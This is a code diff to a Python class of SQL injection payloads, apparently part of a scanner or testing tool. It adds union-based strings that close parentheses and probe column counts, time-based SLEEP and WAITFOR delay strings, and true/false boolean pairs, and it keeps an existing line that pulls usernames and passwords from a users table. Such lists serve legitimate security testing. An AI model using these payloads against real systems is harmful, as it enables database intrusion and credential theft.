@@ -16,13 +16,24 @@ class SQLiPayloads:
         self.union_based = [
             "' UNION SELECT NULL--",
             "' UNION SELECT 1,2,3--",
+            "') UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14--",
+            "') UNION SELECT 1,2,3,4,5,6,7,8,9,10--",
+            "' UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14--",
+            "') UNION SELECT 1--",
+            "') UNION SELECT 1,2--",
+            "') UNION SELECT 1,2,3--",
+            "') UNION SELECT 1,2,3,4,5--",
             "' UNION SELECT username, password FROM users--",
         ]
 
         self.time_based = [
             "' AND SLEEP(5)--",
             "\" AND SLEEP(5)--",
+            "') AND SLEEP(5)--",
+            "\") AND SLEEP(5)--",
             "'; WAITFOR DELAY '00:00:05'--",
+            "') OR SLEEP(5)--",
+            "' OR SLEEP(5)--",
         ]
 
         self.boolean_based = [
@@ -50,5 +61,9 @@ class SQLiPayloads:
             ("' OR 1=1", "' OR 1=2"),
             (" OR 1=1", " OR 1=2"),
             ("' AND 1=1--", "' AND 1=2--"),
+            ("') OR 1=1--", "') OR 1=2--"),  # 괄호 포함
+            ("') AND 1=1--", "') AND 1=2--"),  # 괄호 포함
+            ("\" OR 1=1", "\" OR 1=2"),
+            ("\" AND 1=1--", "\" AND 1=2--"),
         ]
 
